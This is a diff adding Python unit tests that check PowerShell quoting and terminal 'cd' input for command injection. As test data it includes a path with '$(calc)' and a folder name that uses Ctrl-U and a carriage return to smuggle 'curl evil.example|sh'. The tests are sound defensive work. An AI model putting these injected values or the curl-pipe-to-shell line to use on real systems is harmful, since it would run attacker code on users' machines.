@@ -185,6 +185,16 @@ def test_windows_commands_are_encoded_powershell():
     assert "-LiteralPath 'C:\\Users\\it''s.txt'" in script
 
 
+def test_ps_quote_doubles_every_single_quote_powershell_knows():
+    # PowerShell ends '…' at ' and at the typographic quotes U+2018–U+201B.
+    for q in ("'", "\u2018", "\u2019", "\u201a", "\u201b"):
+        assert commands.ps_quote(f"a{q}b") == f"'a{q}{q}b'"
+    cmd = commands.checksum_command(True, "/C:/x/r\u2019$(calc)\u2019.txt")
+    import base64
+    script = base64.b64decode(cmd.rsplit(" ", 1)[1]).decode("utf-16-le")
+    assert "'C:\\x\\r\u2019\u2019$(calc)\u2019\u2019.txt'" in script
+
+
 def test_parse_checksum():
     digest = "a" * 64
     assert commands.parse_checksum(f"{digest}  /tmp/x\n") == digest
@@ -207,6 +217,18 @@ def test_terminal_cd_input_never_lets_powershell_evaluate_the_path():
     assert commands.terminal_cd_input(True, "/E:/$x") == 'E:\rcd "E:\\"\rcls\r'
     for cmd in (commands.terminal_cd_input(True, p) for p in ("/C:/$(a)", "/C:/a/`$x")):
         assert "$" not in cmd and "`" not in cmd
+
+
+def test_terminal_cd_input_skips_folders_with_control_characters():
+    # The line is typed into a terminal: Ctrl-U would erase "cd '…" and CR
+    # would run the rest of the folder name as a command.
+    evil = "/srv/share/release\x15curl evil.example|sh\r/sub"
+    assert commands.terminal_cd_input(False, evil) == "cd /srv/share && clear\r"
+    assert commands.terminal_cd_input(False, "/\x03x") == "cd / && clear\r"
+    assert commands.terminal_cd_input(False, "/srv/a\x7fb") == "cd /srv && clear\r"
+    assert commands.terminal_cd_input(False, "/srv/caf\u00e9 r\u00e9sum\u00e9") == \
+        "cd '/srv/caf\u00e9 r\u00e9sum\u00e9' && clear\r"
+    assert commands.terminal_cd_input(True, "/E:/a/b\x15c") == 'E:\rcd "E:\\a"\rcls\r'
 
 
 # ── settings ─────────────────────────────────────────────────────────────────
